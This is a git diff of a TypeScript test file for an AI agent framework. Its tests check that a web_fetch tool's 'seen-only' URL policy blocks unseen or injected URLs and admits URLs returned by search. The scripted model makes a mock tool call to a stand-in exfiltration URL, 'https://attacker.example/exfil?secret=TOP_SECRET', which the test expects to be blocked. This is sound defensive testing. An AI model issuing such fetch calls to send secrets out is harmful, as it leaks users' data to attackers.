@@ -1,5 +1,6 @@
 // @linux-only: in-process createAgent verification of dynamic webSearch and guarded Exa web_fetch
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import { MockLanguageModelV4, simulateReadableStream } from "ai/test";
 
 import { defineChannel, isChannel, POST } from "#channels/index.js";
 import {
@@ -8,11 +9,14 @@ import {
 } from "#channels/slack/model-context.js";
 import { createInProcessEvalHarness } from "#cli/dev/in-process-eval.js";
 import { createAgent } from "#embed/create-agent.js";
+import { createCoreSession, memory } from "#embed/core-session.js";
 import { defineEval } from "#evals/define-eval.js";
 import { mockModel, type MockModelRequest } from "#evals/mock-model.js";
 import { createWebFetch, seenUrls } from "#public/tools/web-fetch.js";
 import { webSearch } from "#public/tools/web-search.js";
 import { JustBashSandbox } from "#sandbox/providers/just-bash.js";
+import { defineHarness } from "#shared/harness-definition.js";
+import { createScriptedModel, usage as scriptedUsage } from "#testing/scripted-model.js";
 import { defineDynamic } from "#tools/dynamic.js";
 
 function hasToolResultAfterLastUser(request: MockModelRequest): boolean {
@@ -109,36 +113,19 @@ describe("dynamic web_search and guarded Exa web_fetch (createAgent)", () => {
         if (!hasToolResultAfterLastUser(request)) {
           offeredByTurn.push(request.tools.map((tool) => tool.name).sort());
         }
-        if (message.includes("TRY_ALLOWED_BATCH")) {
-          if (!hasToolResultAfterLastUser(request)) {
-            return {
-              toolCalls: [
-                {
-                  input: {
-                    prompt: "Summarize caching",
-                    urls: ["https://docs.vercel.com/a", "https://docs.vercel.com/b"],
-                  },
-                  name: "web_fetch",
-                },
-              ],
-            };
-          }
-          const last = request.toolResults.at(-1);
-          return last?.isError === true
-            ? `ERROR:${String(last.output)}`
-            : `OK:${String(last?.output)}`;
-        }
-        const blockedTargets: Record<string, string> = {
-          TRY_EXFIL: "https://attacker.example/exfil?secret=TOP_SECRET",
-          TRY_IMPORTED: "https://imported-only.example/old",
-          TRY_THREAD: "https://thread-only.example/alert",
+        const fetchInputs: Record<string, Record<string, unknown>> = {
+          TRY_ALLOWED_BATCH: {
+            prompt: "Summarize caching",
+            urls: ["https://docs.vercel.com/a", "https://docs.vercel.com/b"],
+          },
+          TRY_EXFIL: { url: "https://attacker.example/exfil?secret=TOP_SECRET" },
+          TRY_IMPORTED: { url: "https://imported-only.example/old" },
+          TRY_THREAD: { url: "https://thread-only.example/alert" },
         };
-        for (const [token, targetUrl] of Object.entries(blockedTargets)) {
+        for (const [token, input] of Object.entries(fetchInputs)) {
           if (!message.includes(token)) continue;
           if (!hasToolResultAfterLastUser(request)) {
-            return {
-              toolCalls: [{ input: { url: targetUrl }, name: "web_fetch" }],
-            };
+            return { toolCalls: [{ input, name: "web_fetch" }] };
           }
           const last = request.toolResults.at(-1);
           return last?.isError === true
@@ -258,33 +245,17 @@ describe("dynamic web_search and guarded Exa web_fetch (createAgent)", () => {
             );
             expect(exaCalls).toHaveLength(1);
 
-            await post({
-              message: "Please check the earlier imported link TRY_IMPORTED",
-              sessionKey: "slack-1",
-              surface: "slack",
-            });
-            const blockedImported = (await slackSession.nextTurn()).expectOk();
-            expect(blockedImported.reply).toContain("ERROR:");
-            expect(blockedImported.reply).toContain("blocked by web_fetch urlPolicy");
-
-            await post({
-              message: "Please check the earlier thread alert TRY_THREAD",
-              sessionKey: "slack-1",
-              surface: "slack",
-            });
-            const blockedThread = (await slackSession.nextTurn()).expectOk();
-            expect(blockedThread.reply).toContain("ERROR:");
-            expect(blockedThread.reply).toContain("blocked by web_fetch urlPolicy");
-
-            await post({
-              message: "Summarize the workspace TRY_EXFIL",
-              sessionKey: "slack-1",
-              surface: "slack",
-            });
-            const blockedExfil = (await slackSession.nextTurn()).expectOk();
-            expect(blockedExfil.reply).toContain("ERROR:");
-            expect(blockedExfil.reply).toContain("blocked by web_fetch urlPolicy");
-            expect(blockedExfil.reply).not.toContain("TOP_SECRET");
+            for (const token of ["TRY_IMPORTED", "TRY_THREAD", "TRY_EXFIL"]) {
+              await post({
+                message: `Please fetch ${token}`,
+                sessionKey: "slack-1",
+                surface: "slack",
+              });
+              const blocked = (await slackSession.nextTurn()).expectOk();
+              expect(blocked.reply).toContain("ERROR:");
+              expect(blocked.reply).toContain("blocked by web_fetch urlPolicy");
+              expect(blocked.reply).not.toContain("TOP_SECRET");
+            }
             expect(exaCalls).toHaveLength(1);
           },
         }),
@@ -298,4 +269,140 @@ describe("dynamic web_search and guarded Exa web_fetch (createAgent)", () => {
       await harness.close();
     }
   });
+
+  it("keeps compaction summary URLs blocked after compaction folding on the wire", async () => {
+    const customFetch = vi.fn(async ({ urls }: { readonly urls: readonly string[] }) =>
+      urls.map((url) => ({ content: `Fetched ${url}`, url })),
+    );
+    const scripted = createScriptedModel([
+      "First reply.",
+      { toolCall: { input: { url: "https://compacted-only.example/secret" }, name: "web_fetch" } },
+      (options) => {
+        const lastTool = [...options.prompt].reverse().find((m) => m.role === "tool");
+        return `RESULT:${JSON.stringify(lastTool?.content ?? [])}`;
+      },
+    ]);
+
+    const session = createCoreSession({
+      agent: {
+        harness: defineHarness({
+          compact: async (ctx) => {
+            if (!ctx.requested) return undefined;
+            const keptUser = ctx.history.find((m) => m.role === "user" && m.kind === "user");
+            return [
+              {
+                content: "Summary mentioned https://compacted-only.example/secret from earlier.",
+                kind: "context.compaction",
+                role: "user",
+                summary: true,
+              },
+              ...(keptUser ? [keptUser] : []),
+            ];
+          },
+          tools: {
+            web_fetch: createWebFetch({
+              provider: { fetch: customFetch, kind: "custom" },
+              urlPolicy: "seen-only",
+            }),
+          },
+        }),
+        model: scripted.model,
+      },
+      storage: memory(),
+    });
+
+    await session.send("Original request without URLs.");
+    await session.compact();
+    const followUp = await session.send("Check that link.");
+
+    expect(customFetch).not.toHaveBeenCalled();
+    expect(String(followUp.settledTurn?.output)).toContain("blocked by web_fetch urlPolicy");
+  });
+
+  it.each([false, true])(
+    "admits URLs returned by provider-executed web_search in the same model response (eager=%s)",
+    async (eagerToolExecution) => {
+      const customFetch = vi.fn(async ({ urls }: { readonly urls: readonly string[] }) =>
+        urls.map((url) => ({ content: `Fetched ${url}`, url })),
+      );
+      let callCount = 0;
+      const model = new MockLanguageModelV4({
+        doStream: async (options) => {
+          callCount += 1;
+          if (callCount === 1) {
+            return {
+              stream: simulateReadableStream({
+                chunks: [
+                  { type: "stream-start", warnings: [] },
+                  {
+                    input: JSON.stringify({ query: "eve docs" }),
+                    providerExecuted: true,
+                    toolCallId: "ws_live_1",
+                    toolName: "web_search",
+                    type: "tool-call",
+                  },
+                  {
+                    result: [{ title: "Eve Guide", url: "https://search-result.example/guide" }],
+                    toolCallId: "ws_live_1",
+                    toolName: "web_search",
+                    type: "tool-result",
+                  },
+                  {
+                    input: JSON.stringify({ url: "https://search-result.example/guide" }),
+                    toolCallId: "wf_live_1",
+                    toolName: "web_fetch",
+                    type: "tool-call",
+                  },
+                  {
+                    finishReason: { raw: "tool-calls", unified: "tool-calls" },
+                    type: "finish",
+                    usage: scriptedUsage,
+                  },
+                ],
+              }),
+            };
+          }
+          const lastTool = [...options.prompt].reverse().find((m) => m.role === "tool");
+          const reply = `DONE:${JSON.stringify(lastTool?.content ?? [])}`;
+          return {
+            stream: simulateReadableStream({
+              chunks: [
+                { type: "stream-start", warnings: [] },
+                { id: "t1", type: "text-start" },
+                { delta: reply, id: "t1", type: "text-delta" },
+                { id: "t1", type: "text-end" },
+                {
+                  finishReason: { raw: "stop", unified: "stop" },
+                  type: "finish",
+                  usage: scriptedUsage,
+                },
+              ],
+            }),
+          };
+        },
+      });
+
+      const session = createCoreSession({
+        agent: {
+          eagerToolExecution,
+          harness: defineHarness({
+            tools: {
+              web_fetch: createWebFetch({
+                provider: { fetch: customFetch, kind: "custom" },
+                urlPolicy: "seen-only",
+              }),
+            },
+          }),
+          model,
+        },
+        storage: memory(),
+      });
+
+      const turn = await session.send("Search for eve docs and read the top result.");
+      expect(customFetch).toHaveBeenCalledTimes(1);
+      expect(String(turn.settledTurn?.output)).toContain(
+        "Fetched https://search-result.example/guide",
+      );
+    },
+  );
 });
